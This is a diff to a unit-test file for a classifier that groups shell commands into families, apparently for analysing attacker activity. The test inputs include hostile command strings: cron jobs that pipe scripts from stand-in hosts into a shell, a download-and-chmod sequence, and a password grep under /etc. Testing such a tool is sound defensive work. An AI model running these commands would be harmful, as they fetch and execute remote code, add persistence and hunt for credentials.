@@ -29,6 +29,19 @@ class FamilyTests(unittest.TestCase):
         self.assertEqual(ec.family("/bin/uname -a"), "uname")
         self.assertEqual(ec.family("cd /tmp && wget http://x.example/a.sh && chmod +x a.sh"),
                          "cd+wget+chmod")
+        # quoted ; and | are not split; URLs, redirections and $(...) are not details (2026-11-11)
+        a = "(crontab -l 2>/dev/null; echo '*/5 * * * * curl -fsSL http://a.example/s.sh | sh') | crontab -"
+        b = '(crontab -l; echo "* * * * * wget -qO- http://198.51.100.9/x | bash") | crontab -'
+        self.assertEqual(ec.family(a), "crontab+echo")
+        self.assertEqual(ec.family(b), "crontab+echo")
+        self.assertEqual(ec.family('python3 -c "import os; os.setuid(0)"'), "python3")
+        self.assertEqual(ec.family("grep -r password /etc 2>/dev/null"), "grep:/etc")
+        self.assertEqual(ec.family("kill -9 $(pgrep xmrig)"), "kill:xmrig")
+
+    def test_stable_ids(self):
+        self.assertEqual(ec.command_id("uname  -a"), ec.command_id("uname -a"))
+        self.assertRegex(ec.command_id("id"), r"^cmd-[0-9a-f]{10}$")
+        self.assertNotEqual(ec.command_id("id"), ec.command_id("id -u"))
 
 
 class ReplyTests(unittest.TestCase):
